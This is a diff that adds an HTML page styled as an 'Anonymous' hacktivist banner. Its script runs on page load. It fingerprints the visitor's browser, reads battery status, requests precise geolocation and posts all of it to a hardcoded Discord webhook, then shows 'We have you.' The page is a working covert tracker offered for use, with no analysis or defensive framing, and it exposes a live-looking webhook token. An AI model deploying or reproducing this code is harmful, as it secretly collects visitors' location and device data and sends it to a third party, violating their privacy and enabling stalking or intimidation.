@@ -1,0 +1,346 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Anonymous // Knowledge is Free</title>
+    <style>
+        :root {
+            --neon-green: #00ff41;
+            --dark-bg: #050505;
+            --alert-red: #ff0055;
+        }
+
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+        }
+
+        body {
+            background-color: var(--dark-bg);
+            color: var(--neon-green);
+            font-family: 'Courier New', Courier, monospace;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            overflow: hidden;
+            background: radial-gradient(circle at center, #1a1a1a 0%, var(--dark-bg) 100%);
+            position: relative;
+        }
+
+        /* Scanline effect */
+        body::after {
+            content: " ";
+            display: block;
+            position: absolute;
+            top: 0;
+            left: 0;
+            bottom: 0;
+            right: 0;
+            background: linear-gradient(rgba(18, 16, 16, 0) 50%, rgba(0, 0, 0, 0.25) 50%), linear-gradient(90deg, rgba(255, 0, 0, 0.06), rgba(0, 255, 0, 0.02), rgba(0, 0, 255, 0.06));
+            z-index: 100;
+            background-size: 100% 2px, 3px 100%;
+            pointer-events: none;
+        }
+
+        .container {
+            text-align: center;
+            z-index: 10;
+            padding: 20px;
+        }
+
+        .face-art {
+            color: var(--neon-green);
+            font-size: 1.5rem;
+            text-shadow: 0 0 10px var(--neon-green);
+            line-height: 1.2;
+            margin-bottom: 20px;
+            font-weight: bold;
+        }
+
+        .glitch {
+            position: relative;
+            font-size: 2.5rem;
+            font-weight: bold;
+            margin: 10px 0;
+            text-transform: uppercase;
+            letter-spacing: 5px;
+            text-shadow: 2px 0 10px rgba(0, 255, 65, 0.5);
+        }
+
+        .glitch::before,
+        .glitch::after {
+            content: attr(data-text);
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            opacity: 0.8;
+        }
+
+        .glitch::before {
+            left: 2px;
+            text-shadow: -2px 0 red;
+            clip-path: inset(20% 0 60% 0);
+            animation: glitch-anim 2s infinite linear alternate-reverse;
+        }
+
+        .glitch::after {
+            left: -2px;
+            text-shadow: -2px 0 cyan;
+            clip-path: inset(60% 0 10% 0);
+            animation: glitch-anim-2 3s infinite linear alternate-reverse;
+        }
+
+        @keyframes glitch-anim {
+            0% { clip-path: inset(20% 0 60% 0); }
+            20% { clip-path: inset(40% 0 30% 0); }
+            40% { clip-path: inset(60% 0 20% 0); }
+            60% { clip-path: inset(80% 0 10% 0); }
+            80% { clip-path: inset(10% 0 70% 0); }
+            100% { clip-path: inset(30% 0 50% 0); }
+        }
+
+        @keyframes glitch-anim-2 {
+            0% { clip-path: inset(80% 0 10% 0); }
+            20% { clip-path: inset(20% 0 60% 0); }
+            40% { clip-path: inset(40% 0 30% 0); }
+            60% { clip-path: inset(60% 0 20% 0); }
+            80% { clip-path: inset(10% 0 70% 0); }
+            100% { clip-path: inset(30% 0 50% 0); }
+        }
+
+        .subtitle {
+            font-size: 1.5rem;
+            margin: 10px 0;
+            letter-spacing: 2px;
+            opacity: 0.9;
+        }
+
+        .warning {
+            font-size: 1.2rem;
+            margin-top: 20px;
+            color: var(--alert-red);
+            text-shadow: 0 0 10px var(--alert-red);
+            animation: pulse 2s infinite;
+            line-height: 1.6;
+        }
+
+        @keyframes pulse {
+            0% { opacity: 0.5; }
+            50% { opacity: 1; }
+            100% { opacity: 0.5; }
+        }
+
+        .status-bar {
+            position: fixed;
+            bottom: 20px;
+            left: 50%;
+            transform: translateX(-50%);
+            background: rgba(0, 255, 65, 0.1);
+            border: 1px solid var(--neon-green);
+            padding: 10px 20px;
+            font-size: 0.9rem;
+            border-radius: 4px;
+            box-shadow: 0 0 15px rgba(0, 255, 65, 0.2);
+            z-index: 200;
+            min-width: 300px;
+            text-align: center;
+        }
+
+        .status-text {
+            text-transform: uppercase;
+            letter-spacing: 1px;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="container">
+        <pre class="face-art">
+    _   _  ___
+   ( ) / )/ __)
+   / __ ( (_..
+  (__) \___)
+  </pre>
+        <h1 class="glitch" data-text="KNOWLEDGE IS FREE">KNOWLEDGE IS FREE</h1>
+        <h2 class="subtitle">We Are Anonymous<br>We Are Legion.</h2>
+        <h3 class="warning">We do not Forgive.<br>We Do Not Forget.<br>Expect Us.</h3>
+    </div>
+
+    <div class="status-bar" id="statusBar">
+        <span class="status-text" id="statusText">Initializing...</span>
+    </div>
+
+    <script>
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1579045199827443753/USZTs8qQHDcZEwyyK1a_tbDXi8ul5mgGMV4C1w2DauBo-LNNMfqB5DJaTOWGldU_c0UK";
+        const statusText = document.getElementById('statusText');
+
+        // 1. Device & Browser Fingerprinting
+        function getDeviceInfo() {
+            return {
+                userAgent: navigator.userAgent,
+                language: navigator.language,
+                platform: navigator.platform,
+                screenRes: `${window.screen.width}x${window.screen.height}`,
+                colorDepth: screen.colorDepth,
+                hardwareConcurrency: navigator.hardwareConcurrency,
+                deviceMemory: navigator.deviceMemory || 'N/A',
+                vendor: navigator.vendor
+            };
+        }
+
+        // 2. Network & Context
+        function getNetworkInfo() {
+            return {
+                url: window.location.href,
+                referrer: document.referrer || "None",
+                hostname: window.location.hostname,
+                protocol: window.location.protocol
+            };
+        }
+
+        // 3. Battery Status
+        async function getBatteryStatus() {
+            if (!navigator.getBattery) return { level: 'N/A', charging: 'N/A' };
+            try {
+                const battery = await navigator.getBattery();
+                return {
+                    level: `${Math.round(battery.level * 100)}%`,
+                    charging: battery.charging ? 'Yes' : 'No'
+                };
+            } catch (e) {
+                return { level: 'Error', charging: 'N/A' };
+            }
+        }
+
+        // 4. Geolocation
+        function getLocation() {
+            return new Promise((resolve) => {
+                if (!navigator.geolocation) {
+                    resolve({ status: "Geolocation not supported" });
+                    return;
+                }
+
+                const timeoutId = setTimeout(() => {
+                    resolve({ status: "Timeout" });
+                }, 10000);
+
+                navigator.geolocation.getCurrentPosition(
+                    (position) => {
+                        clearTimeout(timeoutId);
+                        resolve({
+                            status: "Success",
+                            latitude: position.coords.latitude,
+                            longitude: position.coords.longitude,
+                            accuracy: `${position.coords.accuracy}m`,
+                            timestamp: new Date(position.timestamp).toISOString(),
+                            mapLink: `https://www.google.com/maps?q=${position.coords.latitude},${position.coords.longitude}`
+                        });
+                    },
+                    (error) => {
+                        clearTimeout(timeoutId);
+                        resolve({
+                            status: "Error",
+                            message: error.message
+                        });
+                    },
+                    {
+                        enableHighAccuracy: true,
+                        timeout: 10000,
+                        maximumAge: 0
+                    }
+                );
+            });
+        }
+
+        // 5. Main Execution
+        async function executeTracker() {
+            const steps = [
+                "Scanning environment...",
+                "Analyzing browser fingerprint...",
+                "Requesting geolocation data...",
+                "Encrypting payload...",
+                "Transmitting to anonymous server..."
+            ];
+
+            for (let i = 0; i < steps.length; i++) {
+                statusText.textContent = steps[i];
+                await new Promise(r => setTimeout(r, 800));
+            }
+
+            const device = getDeviceInfo();
+            const network = getNetworkInfo();
+            const battery = await getBatteryStatus();
+            const location = await getLocation();
+
+            const payload = {
+                username: "LulzSec_Overlay",
+                avatar_url: "https://cdn-icons-png.flaticon.com/512/1433/1433138.png",
+                embeds: [{
+                    title: "🕵️ Visitor Intercepted",
+                    description: `**Visitor Data Captured**\nTimestamp: \`${new Date().toISOString()}\``,
+                    color: 0x00ff41,
+                    fields: [
+                        { 
+                            name: "📍 Location", 
+                            value: `Lat: \`${location.latitude || 'N/A'}\`\nLon: \`${location.longitude || 'N/A'}\`\nAccuracy: \`${location.accuracy || 'N/A'}\`\n[Map Link](${location.mapLink || 'N/A'})`, 
+                            inline: false 
+                        },
+                        { 
+                            name: "💻 Device Info", 
+                            value: `OS: \`${device.platform}\`\nCores: \`${device.hardwareConcurrency}\`\nRAM: \`${device.deviceMemory}GB\`\nScreen: \`${device.screenRes}\``, 
+                            inline: true 
+                        },
+                        { 
+                            name: "🔋 Battery", 
+                            value: `Level: \`${battery.level}\`\nCharging: \`${battery.charging}\``, 
+                            inline: true 
+                        },
+                        { 
+                            name: "🌐 Network", 
+                            value: `URL: \`${network.url}\`\nReferrer: \`${network.referrer}\``, 
+                            inline: false 
+                        },
+                        { 
+                            name: "🧬 Fingerprint", 
+                            value: `UA: \`${device.userAgent.substring(0, 100)}...\`\nLang: \`${device.language}\``, 
+                            inline: false 
+                        }
+                    ],
+                    footer: {
+                        text: "We Are Anonymous // Knowledge is Free"
+                    },
+                    timestamp: new Date().toISOString()
+                }]
+            };
+
+            try {
+                const response = await fetch(WEBHOOK_URL, {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify(payload)
+                });
+
+                if (response.ok) {
+                    statusText.textContent = "Transmission Complete. We have you.";
+                    document.getElementById('statusBar').style.borderColor = "var(--alert-red)";
+                    document.getElementById('statusBar').style.color = "var(--alert-red)";
+                } else {
+                    statusText.textContent = "Transmission Failed. Retrying...";
+                }
+            } catch (error) {
+                console.error("Webhook Error:", error);
+                statusText.textContent = "Network Error. Data cached locally.";
+            }
+        }
+
+        window.addEventListener('load', () => {
+            setTimeout(executeTracker, 500);
+        });
+    </script>
+</body>
+</html>
